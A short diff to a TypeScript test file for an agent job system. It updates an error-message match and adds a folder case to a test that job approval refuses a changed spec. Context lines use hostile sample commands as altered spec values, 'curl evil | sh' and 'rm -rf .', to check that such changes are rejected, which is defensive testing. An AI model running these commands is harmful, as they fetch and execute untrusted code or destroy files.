@@ -186,7 +186,7 @@ test('Agent iteration exhaustion never becomes ready for review', async () =>
     },
   })
   assert.equal(result.status, 'needs_input')
-  assert.match(result.error!, /iteration_limit/)
+  assert.match(result.error!, /model rounds/)
   assert.equal(checks, 0)
 })
 
@@ -304,6 +304,7 @@ test('job approval binds every spec field and refuses a changed approved spec', 
     'repository.source': repository({ source: '/other' }),
     'repository.commonDir': repository({ commonDir: '/other/.git' }),
     'repository.commit': repository({ commit: 'b'.repeat(40) }),
+    'repository.folder': repository({ folder: 'packages/api' }),
     plan: { ...spec, plan: 'other' },
     setup: { ...spec, setup: ['setup-a', 'curl evil | sh'] },
     checks: { ...spec, checks: ['rm -rf .'] },
